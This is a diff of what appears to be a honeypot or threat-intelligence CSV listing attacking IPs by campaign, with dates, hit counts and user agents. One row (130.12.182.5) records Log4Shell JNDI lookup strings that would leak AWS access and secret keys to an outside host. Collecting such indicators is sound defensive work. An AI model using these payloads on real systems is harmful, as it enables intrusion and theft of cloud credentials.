@@ -13,7 +13,7 @@ nemesiis,103.160.213.7,exploit,2026-12-22,2026-12-22,4,nemesiis-cve-2026-142748-
 nemesiis,103.17.154.218,exploit,2026-12-23,2026-12-23,3,
 nemesiis,103.177.240.198,exploit,2026-12-20,2026-12-20,347,Mozilla/5.0 (Windows NT 10.0; Win64; x64) | nemesiis-cve-2026-142748-poc
 nemesiis,103.20.212.141,exploit,2026-12-14,2026-12-14,5,
-nemesiis,103.211.110.10,exploit,2026-12-23,2026-12-26,857,
+nemesiis,103.211.110.10,exploit,2026-12-23,2026-12-26,860,
 nemesiis,103.211.171.52,exploit,2026-12-15,2026-12-15,5,
 nemesiis,103.235.75.153,exploit,2026-12-19,2026-12-20,34,Mozilla/5.0 (Windows NT 10.0; Win64; x64)
 nemesiis,103.236.69.227,exploit,2026-12-21,2026-12-21,39,
@@ -55,7 +55,7 @@ nemesiis,122.114.58.136,exploit,2026-12-18,2026-12-18,71,
 nemesiis,122.116.122.148,exploit,2026-12-20,2026-12-20,92,"Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36"
 nemesiis,122.117.131.179,exploit,2026-12-16,2026-12-16,2,
 nemesiis,122.35.191.6,exploit,2026-12-17,2026-12-17,5,
-nemesiis,128.14.224.248,exploit,2026-12-19,2026-12-26,9559,Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+nemesiis,128.14.224.248,exploit,2026-12-19,2026-12-27,9672,Mozilla/5.0 (Windows NT 10.0; Win64; x64)
 nemesiis,129.148.40.20,exploit,2026-12-21,2026-12-21,1,curl/8.22.0
 nemesiis,129.152.6.214,exploit,2026-12-20,2026-12-20,2,Mozilla/5.0 (Windows NT 10.0; Win64; x64)
 nemesiis,13.140.245.1,exploit,2026-12-15,2026-12-16,142,curl/8.5.0
@@ -92,7 +92,7 @@ nemesiis,146.190.16.237,exploit,2026-12-19,2026-12-19,539,nemesiis-go
 nemesiis,146.70.116.163,exploit,2026-12-16,2026-12-16,14,Mozilla/5.0 (Windows NT 10.0; Win64; x64)
 nemesiis,146.70.117.106,exploit,2026-12-12,2026-12-12,16,nemesiis-cve-2026-142748-poc
 nemesiis,146.70.117.111,exploit,2026-12-13,2026-12-18,3122,Mozilla/5.0 | nemesiis-cve-2026-142748-poc
-nemesiis,146.70.117.62,exploit,2026-12-19,2026-12-26,35738,nemesiis-cve-2026-142748-poc
+nemesiis,146.70.117.62,exploit,2026-12-19,2026-12-27,36064,nemesiis-cve-2026-142748-poc
 nemesiis,146.70.117.83,exploit,2026-12-18,2026-12-19,249,nemesiis-cve-2026-142748-poc
 nemesiis,146.70.144.47,exploit,2026-12-24,2026-12-24,6,
 nemesiis,146.70.192.108,exploit,2026-12-20,2026-12-20,144,Mozilla/5.0
@@ -634,6 +634,7 @@ react2shell,199.46.117.254,exploit,2026-12-24,2026-12-24,1,Mozilla/5.0 (X11; Lin
 react2shell,209.248.26.48,scan,2026-12-25,2026-12-25,2,"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
 react2shell,212.54.182.42,exploit,2026-12-24,2026-12-24,1,Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 Chrome/124 Safari/537.36
 react2shell,34.61.29.137,exploit,2026-12-14,2026-12-14,216,"Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+react2shell,43.128.131.76,exploit,2026-12-26,2026-12-26,5,Mozilla/5.0
 react2shell,43.156.238.207,exploit,2026-12-23,2026-12-23,1,Mozilla/5.0
 react2shell,43.156.55.233,exploit,2026-12-23,2026-12-23,3,Mozilla/5.0
 react2shell,43.173.30.97,exploit,2026-12-14,2026-12-14,1,
@@ -707,7 +708,7 @@ other,108.181.156.209,scan,2026-12-15,2026-12-15,1,
 other,109.105.209.12,scan,2026-12-21,2026-12-21,2,python-httpx/0.28.1
 other,109.105.209.2,scan,2026-12-25,2026-12-25,2,python-httpx/0.28.1
 other,109.105.209.42,exploit,2026-12-24,2026-12-24,1,python-requests/2.31.0
-other,109.105.209.47,exploit,2026-12-24,2026-12-24,2,python-requests/2.31.0
+other,109.105.209.47,exploit,2026-12-24,2026-12-26,3,python-requests/2.31.0
 other,109.105.209.77,exploit,2026-12-26,2026-12-26,1,python-requests/2.31.0
 other,109.105.210.17,exploit,2026-12-26,2026-12-26,1,python-requests/2.31.0
 other,109.105.210.52,scan,2026-12-15,2026-12-15,2,python-httpx/0.28.1
@@ -831,7 +832,7 @@ other,13.86.107.131,scan,2026-12-22,2026-12-22,1,Mozilla/5.0 zgrab/0.x
 other,13.86.107.206,exploit,2026-12-23,2026-12-23,1,Mozilla/5.0 zgrab/0.x
 other,13.86.117.18,scan,2026-12-17,2026-12-17,1,Mozilla/5.0 zgrab/0.x
 other,130.12.181.225,scan,2026-12-25,2026-12-25,2,"Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:125.0) Gecko/20100101 Firefox/125.0 | Mozilla/5.0 (iPhone; CPU iPhone OS 17_4 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.4 Mobile/15E148 Safari/604.1"
-other,130.12.182.5,exploit,2026-12-23,2026-12-26,208,"${jndi:ldap://${env:AWS_ACCESS_KEY_ID}.log4j.check/exploit} | ${jndi:ldap://${env:AWS_SECRET_ACCESS_KEY}.log4j.check/exploit} | ${jndi:ldap://127.0.0.1/test} | ${jndi:ldap://127.0.0.1:1389/a} | Go-http-client/1.1 | Mozilla/5.0 (Linux; Android 14; Pixel 8 Pro) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.6367.82 Mobile Safari/537.36 | Mozilla/5.0 (Linux; Android 14; SM-S928B) AppleWebKit/537.36 (KHTML, like Gecko) SamsungBrowser/24.0 Chrome/117.0.0.0 Mobile Safari/537.36 | Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36 | Mozilla/5.0 (Macintosh; Intel Mac OS X 14_4_1) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.4.1 Safari/605.1.15 | Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 | Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36 | Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36 Edg/124.0.0.0 | Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:125.0) Gecko/20100101 Firefox/125.0 | Mozilla/5.0 (X11; Linux x86_64; rv:125.0) Gecko/20100101 Firefox/125.0 | Mozilla/5.0 (iPhone; CPU iPhone OS 17_4_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.4.1 Mobile/15E148 Safari/604.1"
+other,130.12.182.5,exploit,2026-12-23,2026-12-26,215,"${jndi:ldap://${env:AWS_ACCESS_KEY_ID}.log4j.check/exploit} | ${jndi:ldap://${env:AWS_SECRET_ACCESS_KEY}.log4j.check/exploit} | ${jndi:ldap://127.0.0.1/test} | ${jndi:ldap://127.0.0.1:1389/a} | Go-http-client/1.1 | Mozilla/5.0 (Linux; Android 14; Pixel 8 Pro) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.6367.82 Mobile Safari/537.36 | Mozilla/5.0 (Linux; Android 14; SM-S928B) AppleWebKit/537.36 (KHTML, like Gecko) SamsungBrowser/24.0 Chrome/117.0.0.0 Mobile Safari/537.36 | Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36 | Mozilla/5.0 (Macintosh; Intel Mac OS X 14_4_1) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.4.1 Safari/605.1.15 | Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 | Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36 | Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36 Edg/124.0.0.0 | Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:125.0) Gecko/20100101 Firefox/125.0 | Mozilla/5.0 (X11; Linux x86_64; rv:125.0) Gecko/20100101 Firefox/125.0 | Mozilla/5.0 (iPhone; CPU iPhone OS 17_4_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.4.1 Mobile/15E148 Safari/604.1"
 other,130.12.183.210,exploit,2026-12-21,2026-12-21,1,Go-http-client/1.1
 other,130.12.209.77,exploit,2026-12-24,2026-12-24,1,"Hello, world"
 other,131.100.179.15,exploit,2026-12-19,2026-12-19,7,Mozilla/5.0
@@ -1556,7 +1557,7 @@ other,200.81.165.110,exploit,2026-12-18,2026-12-18,3,Mozilla/5.0
 other,200.81.165.134,exploit,2026-12-22,2026-12-22,1,Mozilla/5.0
 other,200.81.165.194,exploit,2026-12-26,2026-12-26,2,Mozilla/5.0
 other,200.81.166.253,exploit,2026-12-15,2026-12-15,2,Mozilla/5.0
-other,200.81.166.82,exploit,2026-12-26,2026-12-26,11,Mozilla/5.0
+other,200.81.166.82,exploit,2026-12-26,2026-12-26,13,Mozilla/5.0
 other,200.81.170.13,exploit,2026-12-19,2026-12-20,35,Mozilla/5.0
 other,200.81.170.231,exploit,2026-12-18,2026-12-18,5,Mozilla/5.0
 other,200.81.170.47,exploit,2026-12-15,2026-12-15,2,Mozilla/5.0
@@ -2108,13 +2109,13 @@ other,77.67.26.180,scan,2026-12-19,2026-12-19,4,Mozilla/5.0 (compatible; Infrawa
 other,77.67.26.21,scan,2026-12-19,2026-12-19,4,Mozilla/5.0 (compatible; Infrawatch/1.0; +https://infrawat.ch/)
 other,77.67.26.217,scan,2026-12-26,2026-12-26,4,Mozilla/5.0 (compatible; Infrawatch/1.0; +https://infrawat.ch/)
 other,77.83.255.31,scan,2026-12-24,2026-12-25,4,Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/126
-other,78.153.140.147,scan,2026-12-26,2026-12-26,17,"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/116.0.5845.140 Safari/537.36"
+other,78.153.140.147,scan,2026-12-26,2026-12-26,18,"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/116.0.5845.140 Safari/537.36"
 other,78.153.140.148,scan,2026-12-23,2026-12-24,4,"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/116.0.5845.140 Safari/537.36"
 other,78.153.140.250,scan,2026-12-24,2026-12-25,25,"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/116.0.5845.140 Safari/537.36"
-other,78.153.140.251,scan,2026-12-23,2026-12-26,8,"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/116.0.5845.140 Safari/537.36"
+other,78.153.140.251,scan,2026-12-23,2026-12-26,9,"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/116.0.5845.140 Safari/537.36"
 other,78.153.140.252,scan,2026-12-23,2026-12-23,2,"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/116.0.5845.140 Safari/537.36"
 other,78.153.140.39,scan,2026-12-24,2026-12-24,18,"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/116.0.5845.140 Safari/537.36"
-other,78.153.140.40,scan,2026-12-26,2026-12-26,15,"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/116.0.5845.140 Safari/537.36"
+other,78.153.140.40,scan,2026-12-26,2026-12-26,16,"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/116.0.5845.140 Safari/537.36"
 other,78.153.140.43,scan,2026-12-24,2026-12-24,6,"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/116.0.5845.140 Safari/537.36"
 other,78.153.140.50,scan,2026-12-26,2026-12-26,6,"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/116.0.5845.140 Safari/537.36"
 other,78.153.140.93,scan,2026-12-24,2026-12-26,55,"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/116.0.5845.140 Safari/537.36"
